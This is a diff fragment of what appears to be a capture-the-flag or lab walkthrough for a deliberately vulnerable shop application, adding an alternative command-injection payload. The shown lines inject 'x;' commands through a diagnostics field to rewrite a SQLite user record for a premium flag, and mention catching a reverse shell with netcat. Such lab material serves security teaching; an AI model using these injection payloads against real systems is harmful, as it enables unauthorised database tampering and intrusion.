@@ -146,6 +146,8 @@ network. To fit:
 x; python3 -c "import sqlite3;c=sqlite3.connect('/tmp/shop.db');c.execute(\"UPDATE users SET is_premium=1 WHERE username='evilTwin'\");c.commit()"
 ```
 
+`x; sqlite3 /tmp/shop.db "UPDATE users SET is_premium=1 WHERE username='evilTwin'"` does the same.
+
 Reload `/premium` for the `premium` flag. (A reverse shell caught with `nc -lvnp 4444` lets you roam the box, but every flag can be taken straight from the diagnostics box.)
 
 ## Build
